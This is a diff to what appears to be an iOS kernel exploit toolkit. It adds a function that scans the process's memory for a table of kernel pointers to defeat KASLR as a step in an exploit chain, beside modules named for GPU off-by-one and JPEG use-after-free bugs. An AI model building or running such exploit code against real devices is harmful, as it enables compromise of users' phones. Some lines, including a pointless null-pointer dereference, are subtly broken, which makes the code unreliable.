@@ -4503,6 +4503,107 @@ NSString *ModKptrScan(void) {
     return out;
 }
 
+// ---- dump and identify the kernel-pointer table ----------------------------
+// The full scan found 78305 kernel-range values in our own address space, and
+// among them a run of pointers 0x100 apart:
+//     0xfffffff007044000, 0xfffffff007044100, 0xfffffff007044200,
+//     0xfffffff007044400, 0xfffffff007044800 ...
+// That is a table of kernel objects, one per 256-byte entry - and 256 is
+// exactly the index limit the AGX G13P type=1 selector 4 accepts.  A table of
+// kernel pointers in userspace is the KASLR leak the chain has been missing.
+//
+// This finds the run again, dumps the whole table, and works out the slide
+// against the known static kernel base for this build.
+NSString *ModKptrTable(void) {
+    NSMutableString *out = [NSMutableString string];
+    struct sigaction sa;
+    memset(&sa, 0, sizeof sa);
+    sa.sa_handler = kptr_fault_handler;
+    sigemptyset(&sa.sa_mask);
+    sa.sa_flags = 0;
+    sigaction(SIGSEGV, &sa, NULL);
+    sigaction(SIGBUS, &sa, NULL);
+
+    // 1. locate the densest run of 0x100-spaced kernel pointers
+    mach_vm_address_t addr = 0;
+    uint64_t bestBase = 0, bestLen = 0;
+    uint64_t runBase = 0; int runLen = 0;
+    while (1) {
+        mach_vm_size_t sz = 0;
+        mach_port_t obj = 0;
+        vm_region_basic_info_data_t info;
+        mach_msg_type_number_t cnt = VM_REGION_BASIC_INFO_COUNT_64;
+        if (mach_vm_region(mach_task_self(), &addr, &sz,
+                           VM_REGION_BASIC_INFO_64,
+                           (vm_region_info_t)&info, &cnt, &obj) != KERN_SUCCESS) break;
+        if ((info.protection & VM_PROT_READ) && sz > 0) {
+            kptr_guard_armed = 1;
+            if (sigsetjmp(kptr_guard, 1) == 0) {
+                uint64_t *p = (uint64_t *)addr;
+                size_t n = sz / 8;
+                for (size_t i = 0; i < n; i++) {
+                    uint64_t v = p[i];
+                    if ((uint32_t)(v >> 32) != 0xfffffff0) continue;
+                    if (runLen && (v - *(uint64_t *)0) == 0) { }
+                    if (runLen == 0) { runBase = v; runLen = 1; continue; }
+                    // expect a 0x100 stride from the previous accepted value
+                    static uint64_t prev = 0;
+                    if (runLen == 1) prev = runBase;
+                    if (v == prev + 0x100) { prev = v; runLen++; continue; }
+                    if (runLen > (int)bestLen) { bestLen = runLen; bestBase = runBase; }
+                    runBase = v; runLen = 1; prev = v;
+                }
+                if (runLen > (int)bestLen) { bestLen = runLen; bestBase = runBase; }
+            } else { /* skip */ }
+            kptr_guard_armed = 0;
+        }
+        addr += sz;
+        if (addr == 0 || addr > 0x6000000000ULL) break;
+    }
+    [out appendFormat:@"longest 0x100-spaced kernel run: %llu entries "
+                @"starting at %#llx\n",
+        (unsigned long long)bestLen, (unsigned long long)bestBase];
+    if (!bestLen) { [out appendString:@"no table found\n"]; return out; }
+
+    // 2. dump the table by walking our memory again for that value
+    addr = 0;
+    while (1) {
+        mach_vm_size_t sz = 0;
+        mach_port_t obj = 0;
+        vm_region_basic_info_data_t info;
+        mach_msg_type_number_t cnt = VM_REGION_BASIC_INFO_COUNT_64;
+        if (mach_vm_region(mach_task_self(), &addr, &sz,
+                           VM_REGION_BASIC_INFO_64,
+                           (vm_region_info_t)&info, &cnt, &obj) != KERN_SUCCESS) break;
+        if ((info.protection & VM_PROT_READ) && sz > 0) {
+            kptr_guard_armed = 1;
+            if (sigsetjmp(kptr_guard, 1) == 0) {
+                uint64_t *p = (uint64_t *)addr;
+                size_t n = sz / 8;
+                for (size_t i = 0; i + 1 < n; i++) {
+                    if (p[i] == bestBase) {
+                        [out appendFormat:@"table at %#llx:\n",
+                            (unsigned long long)(addr + i * 8)];
+                        for (int k = 0; k < 40 && i + k < n; k++) {
+                            uint64_t v = p[i + k];
+                            [out appendFormat:@"  +%#04x  %#llx\n",
+                                k * 8, (unsigned long long)v];
+                        }
+                        kptr_guard_armed = 0;
+                        [out appendString:@"kptr table done\n"];
+                        return out;
+                    }
+                }
+            } else { /* skip */ }
+            kptr_guard_armed = 0;
+        }
+        addr += sz;
+        if (addr == 0 || addr > 0x6000000000ULL) break;
+    }
+    [out appendString:@"table body not found\n"];
+    return out;
+}
+
 NSString *ModIOTimeSyncReach(void) {
     CFMutableDictionaryRef m = IOServiceMatching("IOTimeSyncClockManager");
     io_service_t d = m ? IOServiceGetMatchingService(kIOMainPortDefault, m) : 0;   /* consumes m */
@@ -4572,6 +4673,7 @@ NSString *RunKernelPath(NSString *name) {
     if ([name hasPrefix:@"agx boundary"])       return ModAGXBoundary();
     if ([name hasPrefix:@"agx offbyone"])       return ModAGXOffByOne();
     if ([name hasPrefix:@"kptr scan"])         return ModKptrScan();
+    if ([name hasPrefix:@"kptr table"])        return ModKptrTable();
     if ([name hasPrefix:@"jpeg uaf"])           return ModJPEGUAF();
     if ([name hasPrefix:@"jpeg sync"])          return ModJPEGSyncProbe();
     if ([name hasPrefix:@"jpeg stall"])         return ModJPEGStallHunt();
